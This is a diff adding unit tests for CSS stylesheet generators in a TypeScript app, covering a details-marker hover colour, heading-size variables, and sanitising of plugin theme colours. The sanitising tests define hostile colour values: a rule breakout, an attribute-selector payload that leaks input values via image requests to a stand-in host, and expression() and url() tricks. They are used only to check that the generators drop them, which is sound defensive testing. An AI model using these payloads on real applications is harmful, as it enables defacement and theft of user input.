@@ -58,6 +58,14 @@ import { mockTheme } from '../../helpers/mockTheme';
 
 describe('generateProseStyles', () => {
 	describe('default options', () => {
+		it('should light the <details> triangle in the accent color on hover and focus', () => {
+			const css = generateProseStyles({ theme: mockTheme });
+			expect(css).toContain('.prose summary { cursor: pointer; }');
+			expect(css).toContain(
+				`.prose summary:hover::marker, .prose summary:focus-visible::marker { color: ${mockTheme.colors.accent}; }`
+			);
+		});
+
 		it('should return a non-empty CSS string', () => {
 			const css = generateProseStyles({ theme: mockTheme });
 			expect(css).toBeTruthy();
@@ -190,7 +198,7 @@ describe('generateProseStyles', () => {
 			const css = generateProseStyles({ theme: mockTheme, compactSpacing: true });
 			// Compact heading margin is 0.25em 0
 			expect(css).toContain(
-				`.prose h1 { color: ${mockTheme.colors.textMain}; font-size: 2em; font-weight: bold; margin: 0.25em 0 !important`
+				`.prose h1 { color: ${mockTheme.colors.textMain}; --maestro-heading-h1-scaled-size: calc(var(--maestro-heading-h1-size) * var(--fp-font-scale, 1)); font-size: var(--maestro-heading-h1-scaled-size, 2em); font-family: var(--maestro-heading-h1-font); font-weight: bold; margin: 0.25em 0 !important`
 			);
 		});
 
@@ -557,6 +565,15 @@ describe('generateTerminalProseStyles', () => {
 		expect(css).toContain(`${scopeSelector} .prose li::marker { font-weight: normal; }`);
 	});
 
+	it('should light the <details> triangle in the accent color on hover and focus', () => {
+		const css = generateTerminalProseStyles(mockTheme, scopeSelector);
+		const s = `${scopeSelector} .prose`;
+		expect(css).toContain(`${s} summary { cursor: pointer; }`);
+		expect(css).toContain(
+			`${s} summary:hover::marker, ${s} summary:focus-visible::marker { color: ${mockTheme.colors.accent}; }`
+		);
+	});
+
 	it('should include extra vertical-align rule for styled first-child content in list items', () => {
 		const css = generateTerminalProseStyles(mockTheme, scopeSelector);
 		expect(css).toContain(`${scopeSelector} .prose li > strong:first-child`);
@@ -693,6 +710,89 @@ describe('generateInlineWizardPreviewProseStyles', () => {
 		expect(css).toContain(
 			'.doc-gen-view.prose, .doc-gen-view .prose li > p:first-child > strong:first-child'
 		);
+	});
+});
+
+// ---------------------------------------------------------------------------
+// Theme colors that are not plain colors (defense in depth for plugin themes)
+// ---------------------------------------------------------------------------
+
+describe('CSS generators and theme colors that are not plain colors', () => {
+	// A value that closes its rule and paints the whole app, and one that adds an
+	// attribute-selector rule that reads an input value through image requests.
+	const BREAKOUT = 'red;} * { background: url(https://x/?a';
+	const EXFILTRATION =
+		'red} input[value^="a"] { background-image: url(https://x/?p=a) } .x { color: red';
+	const hostileTheme: Theme = {
+		...mockTheme,
+		colors: {
+			...mockTheme.colors,
+			textMain: BREAKOUT,
+			accent: EXFILTRATION,
+			accentText: EXFILTRATION,
+			border: 'expression(alert(1))',
+			textDim: 'red\\;',
+			bgActivity: '#123\n}',
+			bgMain: 'url(https://x/a.png)',
+			bgSidebar: 'var(--x)',
+		},
+	};
+
+	const generators: Array<[string, (theme: Theme) => string]> = [
+		['generateProseStyles', (theme) => generateProseStyles({ theme, coloredHeadings: true })],
+		['generateAutoRunProseStyles', (theme) => generateAutoRunProseStyles(theme)],
+		[
+			'generateTerminalProseStyles',
+			(theme) => generateTerminalProseStyles(theme, '.terminal-output'),
+		],
+		[
+			'generateInlineWizardPreviewProseStyles',
+			(theme) => generateInlineWizardPreviewProseStyles(theme, '.preview', 'document'),
+		],
+		['generateDiffViewStyles', (theme) => generateDiffViewStyles(theme)],
+	];
+
+	it.each(generators)('%s writes none of a hostile value', (_name, generate) => {
+		const css = generate(hostileTheme);
+		expect(css).not.toContain('url(');
+		expect(css).not.toContain('* { background');
+		expect(css).not.toContain('input[value');
+		expect(css).not.toContain('expression(');
+		expect(css).not.toContain('var(--x)');
+		expect(css).not.toContain('\\');
+		expect(css).not.toContain('#123');
+	});
+
+	it('drops only the bad color and keeps the declarations around it', () => {
+		const theme: Theme = { ...mockTheme, colors: { ...mockTheme.colors, textMain: BREAKOUT } };
+		const css = generateProseStyles({ theme });
+		expect(css).toContain('.prose p { color: ; margin: 0.5em 0 !important');
+		expect(css).toContain(`.prose a { color: ${mockTheme.colors.accentText}`);
+		expect(css).toContain(`border: 1px solid ${mockTheme.colors.border}`);
+	});
+
+	it('writes every plain color form as it is', () => {
+		const theme: Theme = {
+			...mockTheme,
+			colors: {
+				...mockTheme.colors,
+				textMain: 'rgb(248 248 242 / 90%)',
+				textDim: 'hsl(225deg 27% 51%)',
+				accentText: 'currentColor',
+				border: 'slategray',
+			},
+		};
+		const css = generateProseStyles({ theme });
+		expect(css).toContain('.prose p { color: rgb(248 248 242 / 90%);');
+		expect(css).toContain('color: hsl(225deg 27% 51%)');
+		expect(css).toContain('.prose a { color: currentColor;');
+		expect(css).toContain('border: 1px solid slategray');
+	});
+
+	it('leaves the theme it was given alone', () => {
+		const theme: Theme = { ...mockTheme, colors: { ...mockTheme.colors, textMain: BREAKOUT } };
+		generateTerminalProseStyles(theme, '.terminal-output');
+		expect(theme.colors.textMain).toBe(BREAKOUT);
 	});
 });
 
@@ -1110,5 +1210,34 @@ describe('createMarkdownComponents source-line passthrough', () => {
 		expect(render1('p').props.node).toBeUndefined();
 		expect(render1('li').props.node).toBeUndefined();
 		expect(render1('blockquote').props.node).toBeUndefined();
+	});
+});
+
+describe('heading typography variables', () => {
+	// Every prose stylesheet must read the H1-H6 overrides, and keep its own
+	// size as the fallback so nothing moves until the user customizes a level.
+	const sheets: Array<[string, string, string]> = [
+		['document prose', generateProseStyles({ theme: mockTheme }), '2em'],
+		['chat prose', generateTerminalProseStyles(mockTheme, '.terminal-output'), '2em'],
+		[
+			'streaming wizard preview',
+			generateInlineWizardPreviewProseStyles(mockTheme, '.streaming-preview', 'streaming'),
+			'1.75em',
+		],
+	];
+
+	it.each(sheets)('%s reads the H1 variables with its own fallback size', (_name, css, size) => {
+		expect(css).toContain(
+			`font-size: var(--maestro-heading-h1-scaled-size, ${size}); font-family: var(--maestro-heading-h1-font);`
+		);
+	});
+
+	it('document and chat prose cover all six levels', () => {
+		for (const [, css] of sheets.slice(0, 2)) {
+			for (const level of ['h1', 'h2', 'h3', 'h4', 'h5', 'h6']) {
+				expect(css).toContain(`var(--maestro-heading-${level}-scaled-size,`);
+				expect(css).toContain(`var(--maestro-heading-${level}-font)`);
+			}
+		}
 	});
 });
